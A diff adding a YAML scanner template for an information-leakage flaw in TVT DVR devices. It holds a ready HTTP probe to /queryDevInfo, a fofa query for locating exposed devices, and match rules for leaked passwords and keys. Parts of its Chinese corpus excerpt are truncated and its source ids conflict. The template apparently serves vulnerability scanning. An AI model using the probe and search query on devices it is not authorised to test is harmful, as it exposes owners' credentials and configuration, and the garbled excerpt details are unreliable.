@@ -1,0 +1,141 @@
+Id:
+VulnIde: 'vuln-Tss-6954'
+Name: 'T24-1TVT-DVR-InformationLeakage'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/queryDevInfo'
+    Headers: |-
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+      User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS like Mac OS X) AppleWebKit (KHTML, like Gecko) Version Mobile Safari
+      Content-Type: application/xml
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8" ?>
+      <request version="1.0" systemType="NVMS-9000" clientType="WEB"/>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】T24-1TVT-DVR-InformationLeakage
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ET24-1TVT-DVR-InformationLeakage%3C/h1%3E
+  %3Ch3%3Efofa语法：%3C/h3%3E
+  %3Cp%3Efofa:"v=20180615.01" src="js/lib/require.js" type="text/javascript"%3C/p%3E
+  %3Ch3%3E漏洞复现：%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /queryDevInfo HTTP/1.1
+  Host: ip
+  Accept-Language: en-US,en;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+  Upgrade-Insecure-Requests: 1
+  Connection: keep-alive
+  User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS like Mac OS X) AppleWebKit (KHTML, like Gecko) Version Mobile Safari
+  Content-Length: 103
+  Content-Type: application/xml
+  <?xml version="1.0" encoding="utf-8" ?>
+  <request version="1.0" systemType="NVMS-9000" clientType="WEB"/>
+  %3C/pre%3E
+  # T24-1TVT-DVR-InformationLeakage
+  ### fofa语法：
+  fofa:"v\=20180615.01\" src\=\"js/lib/require.js\" type\=\"text/javascript"
+  ### 漏洞复现：
+  payload：
+  ```http
+  POST /queryDevInfo HTTP/1.1
+  Host: ip
+  Accept-Language: en-US,en;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+  Upgrade-Insecure-Requests: 1
+  Connection: keep-alive
+  User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS like Mac OS X) Ap
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-17484）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117484
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: T24-1TVT-DVR-InformationLeakage
+    Description: |
+      【语料描述】T24-1TVT-DVR-InformationLeakage
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ET24-1TVT-DVR-InformationLeakage%3C/h1%3E
+      %3Ch3%3Efofa语法：%3C/h3%3E
+      %3Cp%3Efofa:"v=20180615.01" src="js/lib/require.js" type="text/javascript"%3C/p%3E
+      %3Ch3%3E漏洞复现：%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /queryDevInfo HTTP/1.1
+      Host: ip
+      Accept-Language: en-US,en;q=0.9
+      Accept-Encoding: gzip, deflate
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+      Upgrade-Insecure-Requests: 1
+      Connection: keep-alive
+      User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS like Mac OS X) AppleWebKit (KHTML, like Gecko) Version Mobile Safari
+      Content-Length: 103
+      Content-Type: application/xml
+      <?xml version="1.0" encoding="utf-8" ?>
+      <request version="1.0" systemType="NVMS-9000" clientType="WEB"/>
+      %3C/pre%3E
+      # T24-1TVT-DVR-InformationLeakage
+      ### fofa语法：
+      fofa:"v\=20180615.01\" src\=\"js/lib/require.js\" type\=\"text/javascript"
+      ### 漏洞复现：
+      payload：
+      ```http
+      POST /queryDevInfo HTTP/1.1
+      Host: ip
+      Accept-Language: en-US,en;q=0.9
+      Accept-Encoding: gzip, deflate
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+      Upgrade-Insecure-Requests: 1
+      Connection: keep-alive
+      User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS like Mac OS X) Ap
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-17484）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-17484)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-17484). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
